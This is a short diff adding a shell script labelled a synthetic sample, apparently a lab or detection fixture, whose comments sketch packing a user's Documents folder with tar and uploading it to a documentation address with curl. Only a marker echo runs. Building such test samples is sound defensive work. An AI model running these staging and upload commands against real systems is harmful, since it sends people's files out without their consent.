@@ -1,0 +1,6 @@
+#!/bin/sh
+# NAZAR synthetic sample: shaped like data staging and upload, pointed at a documentation address (RFC 5737).
+# Nothing is collected; the archive name and target are placeholders and the lines are comments.
+# tar czf /tmp/nazar-lab-stage.tgz /home/labuser/Documents
+# curl -s -X POST --data-binary @/tmp/nazar-lab-stage.tgz http://192.0.2.10/upload
+echo NAZAR-LAB-MARKER
